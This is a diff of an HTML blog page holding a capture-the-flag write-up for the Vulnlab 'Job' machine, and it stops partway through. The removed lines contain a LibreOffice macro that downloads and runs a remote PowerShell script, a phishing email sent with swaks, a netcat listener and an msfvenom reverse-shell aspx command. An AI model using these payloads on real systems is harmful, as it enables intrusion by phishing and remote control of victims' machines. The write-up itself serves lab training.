@@ -1,6 +1,19 @@
-<!DOCTYPE html><html lang="en" data-theme="light"><head><meta charset="UTF-8"><script>if (location.pathname.endsWith('/index.html')) {
-  history.replaceState(history.state, '', location.pathname.slice(0, -10) + location.search + location.hash)
-}</script><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>Job - Vulnlab | serioton</title><meta name="author" content="serioton"><meta name="copyright" content="serioton"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="LibreOffice macro for RCE, SeImpersonatePrivilege for SYSTEM">
+<!DOCTYPE html>
+<html lang="en" data-appearance="auto" data-view="list">
+
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+  <title>Job - Vulnlab · serioton</title>
+  <meta name="color-scheme" content="light dark">
+  <meta name="theme-color" content="#f4f6fa">
+  <link rel="canonical" href="https://seriotonctf.github.io/Job-Vulnlab/">
+  <meta name="google-site-verification" content="LRXlb96eJZdorgjhDUO6FwmpjXL9noPqs730qA_anbg">
+  
+  <link rel="icon" href="/img/cat-icon.png">
+  <link rel="alternate" type="application/atom+xml" title="serioton" href="/atom.xml">
+  
+  <meta name="description" content="LibreOffice macro for RCE, SeImpersonatePrivilege for SYSTEM">
 <meta property="og:type" content="article">
 <meta property="og:title" content="Job - Vulnlab">
 <meta property="og:url" content="https://seriotonctf.github.io/Job-Vulnlab/">
@@ -17,257 +30,344 @@
 <meta property="article:tag" content="phishing">
 <meta property="article:tag" content="seimpersonateprivilege">
 <meta name="twitter:card" content="summary_large_image">
-<meta name="twitter:image" content="https://seriotonctf.github.io/img/thumbnails/job-vulnlab.png"><script type="application/ld+json">{
-  "@context": "https://schema.org",
-  "@type": "BlogPosting",
-  "headline": "Job - Vulnlab",
-  "description": "LibreOffice macro for RCE, SeImpersonatePrivilege for SYSTEM",
-  "mainEntityOfPage": "https://seriotonctf.github.io/Job-Vulnlab/",
-  "url": "https://seriotonctf.github.io/Job-Vulnlab/",
-  "image": "https://seriotonctf.github.io/img/thumbnails/job-vulnlab.svg",
-  "datePublished": "2023-10-25T12:19:27.000Z",
-  "dateModified": "2025-02-13T13:38:27.000Z",
-  "author": [
-    {
-      "@type": "Person",
-      "name": "serioton",
-      "url": "https://seriotonctf.github.io/about/"
-    }
-  ]
-}</script><link rel="shortcut icon" href="/img/iconcat.png"><link rel="canonical" href="https://seriotonctf.github.io/Job-Vulnlab/"><link rel="preconnect" href="//cdn.jsdelivr.net"/><meta name="google-site-verification" content="LRXlb96eJZdorgjhDUO6FwmpjXL9noPqs730qA_anbg"/><link rel="stylesheet" href="/css/index.css?v=5.7.2"><link rel="stylesheet" href="/vendor/fontawesome/css/all.min.css" media="print" onload="this.media='all'"><noscript><link rel="stylesheet" href="/vendor/fontawesome/css/all.min.css"></noscript><link rel="stylesheet" href="/vendor/fancybox/fancybox.min.css" media="print" onload="this.media='all'"><script>
-    (() => {
-      
-    const saveToLocal = {
-      set: (key, value, ttl) => {
-        try {
-          const data = { value }
-
-          if (ttl != null) {
-            data.expiry = Date.now() + ttl * 86400000
-          }
-
-          localStorage.setItem(key, JSON.stringify(data))
-        } catch (e) {
-          console.error(e)
-        }
-      },
-      get: key => {
-        const itemStr = localStorage.getItem(key)
-        if (!itemStr) return
-
-        try {
-          const data = JSON.parse(itemStr)
-
-          if (data.expiry && Date.now() > data.expiry) {
-            localStorage.removeItem(key)
-            return
-          }
-
-          return data.value
-        } catch {
-          localStorage.removeItem(key)
-        }
-      }
-    }
-
-    const scriptCache = new Map()
-    const cssCache = new Map()
-    window.btf = {
-      saveToLocal,
-      getScript: (url, attr = {}) => {
-        if (scriptCache.has(url)) {
-          return scriptCache.get(url)
-        }
-
-        const promise = new Promise((resolve, reject) => {
-          const script = document.createElement('script')
-
-          script.src = url
-          script.async = true
-
-          for (const key in attr) {
-            script.setAttribute(key, attr[key])
-          }
-
-          script.onload = resolve
-          script.onerror = reject
-
-          document.head.appendChild(script)
-        })
-
-        scriptCache.set(url, promise)
-
-        return promise
-      },
-      getCSS: (url, id) => {
-        if (cssCache.has(url)) {
-          return cssCache.get(url)
-        }
-
-        const promise = new Promise((resolve, reject) => {
-          const link = document.createElement('link')
-
-          link.rel = 'stylesheet'
-          link.href = url
-
-          if (id) {
-            link.id = id
-          }
-
-          link.onload = resolve
-          link.onerror = reject
-
-          document.head.appendChild(link)
-        })
-
-        cssCache.set(url, promise)
-
-        return promise
-      },
-      addGlobalFn: (key, fn, name = false, parent = window) => {
-        if (!false && key.startsWith('pjax')) return
-        const globalFn = parent.globalFn || {}
-        globalFn[key] = globalFn[key] || {}
-        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
-        parent.globalFn = globalFn
-      }
-    }
+<meta name="twitter:image" content="https://seriotonctf.github.io/img/thumbnails/job-vulnlab.png">
   
+
+<script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"Job - Vulnlab","description":"LibreOffice macro for RCE, SeImpersonatePrivilege for SYSTEM","url":"https://seriotonctf.github.io/Job-Vulnlab/","mainEntityOfPage":"https://seriotonctf.github.io/Job-Vulnlab/","datePublished":"2023-10-25T12:19:27.000Z","dateModified":"2025-02-13T13:38:27.000Z","author":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"publisher":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"image":"https://seriotonctf.github.io/img/thumbnails/job-vulnlab.svg","keywords":"vulnlab, windows, libreoffice macro, phishing, seimpersonateprivilege"}</script>
+
+  <script>
+    (function () {
+      var d = document.documentElement, s = null;
+      d.classList.add('js');
+      try { s = localStorage.getItem('morpho-appearance'); } catch (e) {}
+      var a = s || d.getAttribute('data-appearance');
+      var dark = a === 'dark' || (a === 'auto' && matchMedia('(prefers-color-scheme: dark)').matches);
+      var v = null;
+      try { v = localStorage.getItem('morpho-view'); } catch (e) {}
+      if (v === 'grid' || v === 'list') d.setAttribute('data-view', v);
+      d.setAttribute('data-appearance', a);
+      d.setAttribute('data-theme', dark ? 'dark' : 'light');
+      if (dark) document.querySelector('meta[name="theme-color"]').content = '#0a0e18';
       
-      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
-      const activateDarkMode = () => {
-        document.documentElement.dataset.theme = 'dark'
-        if (metaThemeColor !== null) {
-          metaThemeColor.setAttribute('content', '#0d0d0d')
-        }
-      }
-      const activateLightMode = () => {
-        document.documentElement.dataset.theme = 'light'
-        if (metaThemeColor !== null) {
-          metaThemeColor.setAttribute('content', '#ffffff')
-        }
-      }
+    })();
+  </script>
+  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/bricolage-grotesque-latin.woff2">
+  
+<link rel="stylesheet" href="/css/morpho.css">
 
-      btf.activateDarkMode = activateDarkMode
-      btf.activateLightMode = activateLightMode
-
-      const theme = saveToLocal.get('theme')
+  <style>
+    :root { --accent: #2547d0; }
+    [data-theme="dark"] { --accent: #7d95ff; }
     
-          const mediaQueryDark = window.matchMedia('(prefers-color-scheme: dark)')
-          const mediaQueryLight = window.matchMedia('(prefers-color-scheme: light)')
+    @view-transition { navigation: auto; }
+  </style>
+  <link rel="apple-touch-icon" href="/img/cat-icon-touch.png">
+  
 
-          if (theme === undefined) {
-            if (mediaQueryLight.matches) activateLightMode()
-            else if (mediaQueryDark.matches) activateDarkMode()
-            else {
-              const hour = new Date().getHours()
-              const start = 6
-              const end = 18
-              const isNight =
-                start < end
-                    ? hour < start || hour >= end
-                    : hour >= start || hour < end
-              isNight ? activateDarkMode() : activateLightMode()
-            }
-            mediaQueryDark.addEventListener('change', e => {
-              if (saveToLocal.get('theme') === undefined) {
-                e.matches ? activateDarkMode() : activateLightMode()
-              }
-            })
-          } else {
-            theme === 'light' ? activateLightMode() : activateDarkMode()
-          }
+
+
+
+<meta name="generator" content="Hexo 6.3.0"><script defer src="https://cloud.umami.is/script.js" data-website-id="d3055fdb-ca5d-4cda-9e97-594c34c16316" data-domains="seriotonctf.github.io"></script></head>
+
+<body class="is-post">
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header" data-header>
+  <div class="header-inner">
+    <a class="brand" href="/" aria-label="serioton">
+      
+<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
+  <defs>
+    <linearGradient id="wing-sheen-h" x1="0" y1="0" x2="1" y2="1">
+      <stop offset="0" stop-color="var(--sheen-a)"/>
+      <stop offset=".55" stop-color="var(--sheen-b)"/>
+      <stop offset="1" stop-color="var(--sheen-c)"/>
+    </linearGradient>
+  </defs>
+  <g fill="url(#wing-sheen-h)">
+    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
+    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
+    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
+    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
+  </g>
+  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
+</svg>
+
+      <span class="brand-name">serioton</span>
+    </a>
+    <nav class="site-nav" aria-label="Primary" data-nav>
+      <ul>
         
+          <li><a href="/">Home</a></li>
+        
+          <li><a href="/categories/cheatsheet/">Cheatsheets</a></li>
+        
+          <li><a href="/archives/">Archives</a></li>
+        
+          <li><a href="/tags/">Tags</a></li>
+        
+          <li><a href="/categories/">Categories</a></li>
+        
+          <li><a href="/about/">About</a></li>
+        
+      </ul>
+    </nav>
+    <div class="header-actions">
       
-      const asideStatus = saveToLocal.get('aside-status')
-      if (asideStatus !== undefined) {
-        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
-      }
+      <button class="search-trigger" type="button" data-search-open>
+        <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m21 21-4.34-4.34" /><circle cx="11" cy="11" r="8" /></svg>
+        <span class="search-trigger-label">Search</span>
+        <kbd class="search-trigger-kbd" data-mod-key aria-hidden="true">Ctrl K</kbd>
+      </button>
+      
+      <button class="icon-btn appearance-btn" type="button" data-appearance-toggle
+              data-label-light="Switch to light" data-label-dark="Switch to dark"
+              aria-label="Color scheme">
+        <span class="ap ap-light"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4" /><path d="M12 2v2" /><path d="M12 20v2" /><path d="m4.93 4.93 1.41 1.41" /><path d="m17.66 17.66 1.41 1.41" /><path d="M2 12h2" /><path d="M20 12h2" /><path d="m6.34 17.66-1.41 1.41" /><path d="m19.07 4.93-1.41 1.41" /></svg></span>
+        <span class="ap ap-dark"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M20.985 12.486a9 9 0 1 1-9.473-9.472c.405-.022.617.46.402.803a6 6 0 0 0 8.268 8.268c.344-.215.825-.004.803.401" /></svg></span>
+      </button>
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-expanded="false" aria-label="Open menu"
+              data-label-open="Open menu" data-label-close="Close menu">
+        <span class="menu-lines" aria-hidden="true"><i></i><i></i></span>
+      </button>
+    </div>
+  </div>
+  <div class="read-progress" data-progress aria-hidden="true"></div>
+</header>
+
+  <main id="main" class="main" tabindex="-1">
     
+    
+<article class="post" style="--h: 298">
+  <header class="post-head has-cover">
+    <div class="post-wash" aria-hidden="true"></div>
+    <div class="wrap post-head-inner">
       
-    const detectApple = () => {
-      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
-        document.documentElement.classList.add('apple')
-      }
-    }
-    detectApple()
-  
-    })()
-  </script><script>const GLOBAL_CONFIG = {
-  root: '/',
-  algolia: undefined,
-  localSearch: {"path":"/search.xml","preload":false,"top_n_per_article":1,"unescape":false,"pagination":{"enable":false,"hitsPerPage":8},"languages":{"hits_empty":"No results found for: ${query}","hits_stats":"${hits} articles found"}},
-  translate: undefined,
-  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":400,"highlightFullpage":false,"highlightMacStyle":false},
-  copy: {
-    success: 'Copy Successful',
-    error: 'Copy Failed',
-    noSupport: 'Browser Not Supported'
-  },
-  relativeDate: {
-    homepage: false,
-    post: false
-  },
-  runtime: '',
-  dateSuffix: {
-    just: 'Just now',
-    min: 'minutes ago',
-    hour: 'hours ago',
-    day: 'days ago',
-    month: 'months ago'
-  },
-  copyright: undefined,
-  lightbox: 'fancybox',
-  Snackbar: undefined,
-  infinitegrid: {
-    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.1/dist/infinitegrid.min.js',
-    buttonText: 'Load More'
-  },
-  isPhotoFigcaption: false,
-  islazyloadPlugin: false,
-  isAnchor: false,
-  percent: {
-    toc: true,
-    rightside: false,
-  },
-  autoDarkmode: true
-}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
-  title: 'Job - Vulnlab',
-  isHighlightShrink: false,
-  isToc: true,
-  pageType: 'post'
-}</script><script>(function(){var p=location.pathname;if(p.indexOf('/mochi/')===0){try{localStorage.removeItem('blog-theme')}catch(e){}location.replace(p.slice(6)+location.search+location.hash)}})()</script><link rel="preload" as="font" type="font/woff2" href="/fonts/iosevka/iosevka-latin-400-normal.woff2" crossorigin><style>@font-face { font-family: Iosevka; font-style: normal; font-weight: 400; font-display: swap; src: url('/fonts/iosevka/iosevka-latin-400-normal.woff2') format('woff2'); } @font-face { font-family: Iosevka; font-style: normal; font-weight: 700; font-display: swap; src: url('/fonts/iosevka/iosevka-latin-700-normal.woff2') format('woff2'); } @font-face { font-family: Iosevka; font-style: italic; font-weight: 400; font-display: swap; src: url('/fonts/iosevka/iosevka-latin-400-italic.woff2') format('woff2'); } @font-face { font-family: Iosevka; font-style: italic; font-weight: 700; font-display: swap; src: url('/fonts/iosevka/iosevka-latin-700-italic.woff2') format('woff2'); } body, button, input, select, textarea, code, pre, kbd, samp { font-family: Iosevka, monospace; }</style><link rel="preload" as="image" href="/img/site-header.webp" fetchpriority="high"><script defer src="/js/reading.js"></script><link rel="stylesheet" href="/css/polish.css"><link rel="stylesheet" href="/css/reading.css"><meta name="generator" content="Hexo 6.3.0"><link rel="alternate" href="/atom.xml" title="serioton" type="application/atom+xml">
-<script defer src="https://cloud.umami.is/script.js" data-website-id="d3055fdb-ca5d-4cda-9e97-594c34c16316" data-domains="seriotonctf.github.io"></script></head><body><div class="bg-animation" id="web_bg" style="background-image: url(/img/site-header.webp);"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/cat.webp" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar" loading='lazy'/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">Articles</div><div class="length-num">28</div></a><a href="/tags/"><div class="headline">Tags</div><div class="length-num">84</div></a><a href="/categories/"><div class="headline">Categories</div><div class="length-num">3</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> Home</span></a></div><div class="menus_item"><a class="site-page" href="/categories/cheatsheet/"><i class="fa-fw fas fa-book"></i><span> Cheatsheets</span></a></div><div class="menus_item"><span class="site-page group hide"><i class="fa-fw fas fa-compass"></i><span> Browse</span><i class="fas fa-chevron-down"></i></span><ul class="menus_item_child"><li><a class="site-page child" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> Archives</span></a></li><li><a class="site-page child" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> Tags</span></a></li><li><a class="site-page child" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> Categories</span></a></li></ul></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-heart"></i><span> About</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg fixed" id="page-header" style="background-image: url(/img/site-header.webp);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><img class="site-icon" src="/img/cat.webp" alt="Logo" loading='lazy'><span class="site-name">serioton</span></a><a class="nav-page-title" href="/"><span class="site-name">Job - Vulnlab</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  Back to Home</span></span></a></span><div id="menus"><div id="search-button"><span class="site-page social-icon search" role="button" tabindex="0" aria-label="Search articles" aria-keyshortcuts="/ Control+k Meta+k"><i class="fas fa-search fa-fw"></i><span> Search</span><kbd>/</kbd></span></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> Home</span></a></div><div class="menus_item"><a class="site-page" href="/categories/cheatsheet/"><i class="fa-fw fas fa-book"></i><span> Cheatsheets</span></a></div><div class="menus_item"><span class="site-page group hide"><i class="fa-fw fas fa-compass"></i><span> Browse</span><i class="fas fa-chevron-down"></i></span><ul class="menus_item_child"><li><a class="site-page child" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> Archives</span></a></li><li><a class="site-page child" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> Tags</span></a></li><li><a class="site-page child" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> Categories</span></a></li></ul></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-heart"></i><span> About</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">Job - Vulnlab</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">Created</span><time class="post-meta-date-created" datetime="2023-10-25T12:19:27.000Z" title="Created 2023-10-25 12:19:27">2023-10-25</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">Updated</span><time class="post-meta-date-updated" datetime="2025-02-13T13:38:27.000Z" title="Updated 2025-02-13 13:38:27">2025-02-13</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/writeups/">writeups</a></span><span class="post-meta-separator">|</span><span class="read-time"><i class="far fa-clock fa-fw"></i> 3 min read</span></div><div class="meta-secondline"></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><p>Job is a medium windows machine from Vulnlab created by xct. It involves getting Remote Code Execution (RCE) via Macros in LibreOffice Documents and exploiting <code>SeImpersonatePrivilege</code> for Privilege Escalation.</p>
-<h1 id="Recon"><a href="#Recon" class="headerlink" title="Recon"></a>Recon</h1><h2 id="NMAP"><a href="#NMAP" class="headerlink" title="NMAP"></a>NMAP</h2><figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">Starting Nmap 7.94 ( https://nmap.org ) at 2023-10-23 13:52 EDT</span><br><span class="line">Nmap scan report for 10.10.69.83</span><br><span class="line">Host is up (0.083s latency).</span><br><span class="line">Not shown: 996 filtered tcp ports (no-response)</span><br><span class="line">PORT     STATE SERVICE       VERSION</span><br><span class="line">25/tcp   open  smtp          hMailServer smtpd</span><br><span class="line">| smtp-commands: JOB, SIZE 20480000, AUTH LOGIN, HELP</span><br><span class="line">|_ 211 DATA HELO EHLO MAIL NOOP QUIT RCPT RSET SAML TURN VRFY</span><br><span class="line">80/tcp   open  http          Microsoft IIS httpd 10.0</span><br><span class="line">|_http-server-header: Microsoft-IIS/10.0</span><br><span class="line">|_http-title: Job.local</span><br><span class="line">| http-methods:</span><br><span class="line">|_  Potentially risky methods: TRACE</span><br><span class="line">445/tcp  open  microsoft-ds?</span><br><span class="line">3389/tcp open  ms-wbt-server Microsoft Terminal Services</span><br><span class="line">| rdp-ntlm-info:</span><br><span class="line">|   Target_Name: JOB</span><br><span class="line">|   NetBIOS_Domain_Name: JOB</span><br><span class="line">|   NetBIOS_Computer_Name: JOB</span><br><span class="line">|   DNS_Domain_Name: job</span><br><span class="line">|   DNS_Computer_Name: job</span><br><span class="line">|   Product_Version: 10.0.20348</span><br><span class="line">|_  System_Time: 2023-10-23T17:52:39+00:00</span><br><span class="line">| ssl-cert: Subject: commonName=job</span><br><span class="line">| Not valid before: 2023-10-22T17:51:29</span><br><span class="line">|_Not valid after:  2024-04-22T17:51:29</span><br><span class="line">|_ssl-date: 2023-10-23T17:53:18+00:00; -1s from scanner time.</span><br><span class="line">Service Info: Host: JOB; OS: Windows; CPE: cpe:/o:microsoft:windows</span><br></pre></td></tr></table></figure>
-<p>The Nmap scan tells us there are four ports open, SMTP on port 25, HTTP on port 80, SMB on port 445, and RDP on port 3389. It also tells us there is the <code>job.local</code> domain, so let’s add that to our hosts file.</p>
+        <nav class="crumbs" aria-label="Category">
+          <a style="--cat-l:#2f5bd3;--cat-d:#8aa8ff" href="/categories/writeups/">writeups</a>
+        </nav>
+      
+      <h1 class="post-title">Job - Vulnlab</h1>
+      <p class="post-lede">LibreOffice macro for RCE, SeImpersonatePrivilege for SYSTEM</p>
+      
+<ul class="post-meta">
+  <li><time datetime="2023-10-25T12:19:27.000Z">Oct 25, 2023</time></li>
+  <li class="meta-updated">Updated <time datetime="2025-02-13T13:38:27.000Z">Feb 13, 2025</time></li>
+  <li>2 min read</li>
+  <li class="meta-words">394 words</li>
+</ul>
+
+      
+        <figure class="post-cover"><img src="/img/thumbnails/job-vulnlab.svg" alt="" fetchpriority="high"></figure>
+      
+    </div>
+  </header>
+
+  <div class="wrap post-grid">
+    <div class="post-main">
+      <div class="prose" data-prose
+           data-copy="Copy" data-copied="Copied"
+           data-expand="Show all {n} lines" data-collapse="Collapse"
+           data-fold="30"
+           data-code-copy="1"
+           data-lightbox="1">
+        <p>Job is a medium windows machine from Vulnlab created by xct. It involves getting Remote Code Execution (RCE) via Macros in LibreOffice Documents and exploiting <code>SeImpersonatePrivilege</code> for Privilege Escalation.</p>
+<h1 id="Recon"><a href="#Recon" class="headerlink" title="Recon"></a>Recon</h1><h2 id="NMAP"><a href="#NMAP" class="headerlink" title="NMAP"></a>NMAP</h2><figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">Starting Nmap 7.94 ( https://nmap.org ) at 2023-10-23 13:52 EDT</span><br><span class="line">Nmap scan report for 10.10.69.83</span><br><span class="line">Host is up (0.083s latency).</span><br><span class="line">Not shown: 996 filtered tcp ports (no-response)</span><br><span class="line">PORT     STATE SERVICE       VERSION</span><br><span class="line">25/tcp   open  smtp          hMailServer smtpd</span><br><span class="line">| smtp-commands: JOB, SIZE 20480000, AUTH LOGIN, HELP</span><br><span class="line">|_ 211 DATA HELO EHLO MAIL NOOP QUIT RCPT RSET SAML TURN VRFY</span><br><span class="line">80/tcp   open  http          Microsoft IIS httpd 10.0</span><br><span class="line">|_http-server-header: Microsoft-IIS/10.0</span><br><span class="line">|_http-title: Job.local</span><br><span class="line">| http-methods:</span><br><span class="line">|_  Potentially risky methods: TRACE</span><br><span class="line">445/tcp  open  microsoft-ds?</span><br><span class="line">3389/tcp open  ms-wbt-server Microsoft Terminal Services</span><br><span class="line">| rdp-ntlm-info:</span><br><span class="line">|   Target_Name: JOB</span><br><span class="line">|   NetBIOS_Domain_Name: JOB</span><br><span class="line">|   NetBIOS_Computer_Name: JOB</span><br><span class="line">|   DNS_Domain_Name: job</span><br><span class="line">|   DNS_Computer_Name: job</span><br><span class="line">|   Product_Version: 10.0.20348</span><br><span class="line">|_  System_Time: 2023-10-23T17:52:39+00:00</span><br><span class="line">| ssl-cert: Subject: commonName=job</span><br><span class="line">| Not valid before: 2023-10-22T17:51:29</span><br><span class="line">|_Not valid after:  2024-04-22T17:51:29</span><br><span class="line">|_ssl-date: 2023-10-23T17:53:18+00:00; -1s from scanner time.</span><br><span class="line">Service Info: Host: JOB; OS: Windows; CPE: cpe:/o:microsoft:windows</span><br></pre></td></tr></table></div></figure>
+<p>The Nmap scan tells us there are four ports open, SMTP on port 25, HTTP on port 80, SMB on port 445, and RDP on port 3389. It also tells us there is the <code class="nb">job.local</code> domain, so let’s add that to our hosts file.</p>
 <h1 id="Web"><a href="#Web" class="headerlink" title="Web"></a>Web</h1><p>If we go to the website on port 80, we can see a note saying </p>
-<figure class="highlight plaintext short"><table><tr><td class="code"><pre><span class="line">Please send your application to career@job.local! We recently switched to using open source products - please send your cv as a libre office document.</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">Please send your application to career@job.local! We recently switched to using open source products - please send your cv as a libre office document.</span><br></pre></td></tr></table></div></figure>
 <h1 id="Shell-as-jack-black"><a href="#Shell-as-jack-black" class="headerlink" title="Shell as jack.black"></a>Shell as jack.black</h1><p>The note on the website is hinting towards crafting a malicious macro and use it to get RCE. To do this, I will follow this great writeup by 0xdf which has a section that explains how to make a malicious macro that will run a system command upon opening it <a target="_blank" rel="noopener" href="https://0xdf.gitlab.io/2020/02/01/htb-re.html">https://0xdf.gitlab.io/2020/02/01/htb-re.html</a>.<br>The payload I am going to use is the following</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">REM  *****  BASIC  *****</span><br><span class="line"></span><br><span class="line">Sub Main</span><br><span class="line"></span><br><span class="line">	Shell(&quot;cmd /c powershell &quot;&quot;iex(new-object net.webclient).downloadstring(&#x27;http://10.8.0.210/shell.ps1&#x27;)&quot;&quot;&quot;)</span><br><span class="line"></span><br><span class="line">End Sub</span><br></pre></td></tr></table></figure>
-<p>Now after saving our file as <code>&lt;filename&gt;.odt</code>, let’s start a python server and a netcat listener</p>
-<figure class="highlight plaintext short"><table><tr><td class="code"><pre><span class="line">python3 -m http.server 80</span><br></pre></td></tr></table></figure>
-<figure class="highlight plaintext short"><table><tr><td class="code"><pre><span class="line">nc -nlvp 443</span><br></pre></td></tr></table></figure>
-<p>At this point all we have to do is send the malicious file to the email that was written on the website <code>career@job.local</code>. I will use the <code>sawks</code> command to send the file</p>
-<figure class="highlight plaintext terminal short"><table><tr><td class="code"><pre><span class="line cmd"><span class="prompt">$ </span>swaks <span class="arg">--to</span> career@job.local <span class="arg">--header</span> <span class="str">&quot;CV&quot;</span> <span class="arg">--body</span> <span class="str">&quot;meow&quot;</span> <span class="arg">--attach</span> meow.odt <span class="arg">--server</span> job.local</span></pre></td></tr></table></figure>
-<p>Wait for a few seconds and we get a shell as the user <code>jack.black</code> and we can read the user flag.</p>
-<figure class="highlight plaintext terminal"><table><tr><td class="code"><pre><span class="line cmd"><span class="prompt">$ </span>nc <span class="arg">-nlvp</span> 443</span><span class="line out"><br>listening on [any] 443 ...</span><span class="line out"><br>connect to [10.8.0.210] from (UNKNOWN) [10.10.69.83] 54092</span><span class="line out"><br></span><span class="line cmd"><br><span class="prompt">PS C:\Program Files\LibreOffice\program&gt; </span>whoami</span><span class="line out"><br>job\jack.black</span></pre></td></tr></table></figure>
-<h1 id="PrivEsc"><a href="#PrivEsc" class="headerlink" title="PrivEsc"></a>PrivEsc</h1><h2 id="Shell-as-apppool-defaultapppool"><a href="#Shell-as-apppool-defaultapppool" class="headerlink" title="Shell as apppool\defaultapppool"></a>Shell as apppool\defaultapppool</h2><p>If we go to the web root directory <code>C:\inetpub\wwwroot</code>, we can see that we can write there, and since the web server is running as service account we can get a shell as that account and then use something like <code>SeImpersonatePrivilege</code> to escalate privileges.<br>Let’s prepare our <code>aspx</code> shell using <code>msfvenom</code></p>
-<figure class="highlight plaintext terminal short"><table><tr><td class="code"><pre><span class="line cmd"><span class="prompt">$ </span>msfvenom <span class="arg">-p</span> windows/x64/shell_reverse_tcp LHOST=10.8.0.210 LPORT=443 <span class="arg">-f</span> aspx <span class="arg">-o</span> exploit.aspx</span></pre></td></tr></table></figure>
-<p>Now we need to transfer it to the target machine and put it inside the <code>wwwroot</code> folder </p>
